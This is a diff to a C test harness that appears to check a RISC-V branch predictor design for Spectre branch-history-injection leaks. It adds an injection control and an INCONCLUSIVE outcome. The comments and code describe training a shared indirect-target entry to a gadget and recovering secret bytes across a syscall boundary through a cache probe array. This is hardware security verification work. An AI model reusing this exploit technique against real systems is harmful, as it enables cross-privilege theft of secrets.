@@ -6,9 +6,13 @@
  * tag on its GHR/PHR and never clears them on context switch
  * (RAPT_SFENCE_KEEP_STATE=3), so an attacker can inject a branch history that
  * makes a victim indirect branch alias an attacker-trained ITT entry
- * (idx = pc[5:1]^ghr[4:0]).  The attacker primes the history with a fixed
- * branch chain, trains the shared ITT entry to a gadget, crosses a syscall
- * boundary, and the victim's indirect branch transiently redirects to it.
+ * (idx = pc[5:1]^fold[4:0], fold = ghr[13:0]^ghr[27:14]).  The attacker primes
+ * the history with a fixed branch chain, trains the shared ITT entry to a
+ * gadget, crosses a syscall boundary, and the victim's indirect branch
+ * transiently redirects to it.  On the current RV64 preset PcIsolation
+ * (rapt_bpu.sv) also tags ITT entries with the VA MSB, separating the user and
+ * kernel halves, so a cross-privilege alias must additionally match that bit;
+ * the positive control reports INCONCLUSIVE if the channel cannot be validated.
  * Multi-byte: the gadget leaks secret_str[leak_index].
  *
  * Transient isolation: training the attacker site architecturally executes its
@@ -130,10 +134,17 @@ int main(void) {
     sc_fence();
     gadget_secret();
     sc_fence();
-    sc_probe_array_l1(probe_array, &g, &pos, 0xb0b + r);
+    sc_probe_array_pos_l1(probe_array, &g, &pos, 0xb0b + r, expect);
     pos.rounds++;
   }
-  int pos_ok = pos.hits[expect] >= R / 2;
+  int pos_ok = sc_pos_ok(&pos, expect, R);
+  /* Injection control: same-site indirect misprediction certifies the
+   * redirect+window machinery (the syscall boundary keeps predictor state, so
+   * the ITT redirect must still fire); failure => INCONCLUSIVE, not immunity. */
+  int inj_ok = sc_inject_pos_l1(al.a, gadget_secret, benign, probe_array, &g,
+                                expect, R);
+  int ctrl_ok = pos_ok && inj_ok;
+  printf("[spectre-bhi] controls probe=%d inject=%d\n", pos_ok, inj_ok);
 
   uint8_t recovered[SECURITY_SECRET_LEN];
   uint32_t scores[SECURITY_SECRET_LEN];
@@ -165,20 +176,21 @@ int main(void) {
     sc_probe_array_l1(probe_array, &g, &nul, 0x3333 + r);
     nul.rounds++;
   }
-  sc_decision_t d = sc_decide(&atk, &nul, expect, pos_ok);
-  sc_result("spectre-bhi", &d, pos_ok, expect, R, &g);
-  int multibit_ok = pos_ok && matched >= (SECURITY_SECRET_LEN + 1) / 2;
-  printf("SCRESULT spectre-bhi-multibit %s pos=%d leaked=%d/%d rounds=%u\n",
-         multibit_ok ? "VULNERABLE" : "NOT_VULNERABLE", pos_ok, matched,
-         SECURITY_SECRET_LEN, (unsigned)R);
+  sc_decision_t d = sc_decide(&atk, &nul, expect, ctrl_ok);
+  sc_result_inj("spectre-bhi", &d, pos_ok, inj_ok, expect, R, &g);
+  int multibit_ok = ctrl_ok && matched >= (SECURITY_SECRET_LEN + 1) / 2;
+  printf("SCRESULT spectre-bhi-multibit %s pos=%d inj=%d leaked=%d/%d rounds=%u\n",
+         !ctrl_ok ? "INCONCLUSIVE" : (multibit_ok ? "VULNERABLE" : "NOT_VULNERABLE"),
+         pos_ok, inj_ok, matched, SECURITY_SECRET_LEN, (unsigned)R);
   printf("[spectre-bhi] recovered %d/%d bytes: ", matched, SECURITY_SECRET_LEN);
   for (int i = 0; i < SECURITY_SECRET_LEN; i++)
     putchar((recovered[i] > 31 && recovered[i] < 127) ? recovered[i] : '?');
   putchar('\n');
   if (multibit_ok || d.verdict == SC_VULNERABLE)
     printf("[spectre-bhi] VULNERABLE: branch history injection leak\n");
-  else if (!pos_ok)
-    printf("[spectre-bhi] INCONCLUSIVE: positive control failed\n");
+  else if (!ctrl_ok)
+    printf("[spectre-bhi] INCONCLUSIVE: probe=%d inject=%d control failed\n",
+           pos_ok, inj_ok);
   else
     printf("[spectre-bhi] NOT VULNERABLE or insufficient signal\n");
   sc_alias_free(&al);
